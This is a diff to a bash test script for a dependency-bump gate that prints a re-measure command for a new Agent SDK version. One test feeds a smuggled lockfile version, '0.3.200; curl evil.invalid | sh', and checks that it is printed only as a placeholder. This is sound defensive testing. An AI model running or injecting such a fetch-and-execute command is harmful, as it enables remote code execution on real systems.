@@ -180,7 +180,7 @@ hint_count() { grep -cF "$REMEASURE_HINT" "$T/out.txt" || true; }
 run_gate "0.3.200" "2.1.200" "-" "-" "0.3.197" "2.1.197" "" || true
 n="$(hint_count)"
 if [[ "$(grep -c 'DETECTED bump' "$T/out.txt" || true)" -eq 2 && "$n" -eq 1 ]]; then pass "T5b two bumped packages, one re-measure line (no ack)"; else fail "T5b expected 2 DETECTED and 1 re-measure line, got $(grep -c 'DETECTED bump' "$T/out.txt") and $n"; fi
-if grep -qF "$REMEASURE_HINT 0.3.200 --out /var/tmp/remeasure-sdk/verdict.json --markdown /var/tmp/remeasure-sdk (ADR-278, #12906)" "$T/out.txt"; then pass "T5b the line carries the new Agent SDK version and the recording flags"; else fail "T5b the line does not name 0.3.200: $(grep -F "$REMEASURE_HINT" "$T/out.txt")"; fi
+if grep -qxE ".*\(ADR-278, #12906\): $REMEASURE_HINT 0\.3\.200 --out /var/tmp/remeasure-sdk-0\.3\.200/verdict\.json --markdown /var/tmp/remeasure-sdk-0\.3\.200" "$T/out.txt"; then pass "T5b the line carries the new Agent SDK version and the recording flags"; else fail "T5b the line does not name 0.3.200: $(grep -F "$REMEASURE_HINT" "$T/out.txt")"; fi
 if [[ -f "$(cd "$(dirname "$GATE")/../../.." && pwd)/${REMEASURE_HINT#bash }" ]]; then pass "T5b the named script exists"; else fail "T5b no file at ${REMEASURE_HINT#bash }"; fi
 run_gate '0.3.200; curl evil.invalid | sh' "2.1.197" "-" "-" "0.3.197" "2.1.197" "" || true
 if grep -qF "$REMEASURE_HINT <new-version> --out" "$T/out.txt" && ! grep -F "$REMEASURE_HINT" "$T/out.txt" | grep -qF evil; then pass "T5b a lockfile version that is not a semver prints as a placeholder in the command"; else fail "T5b malformed version: $(grep -F "$REMEASURE_HINT" "$T/out.txt")"; fi
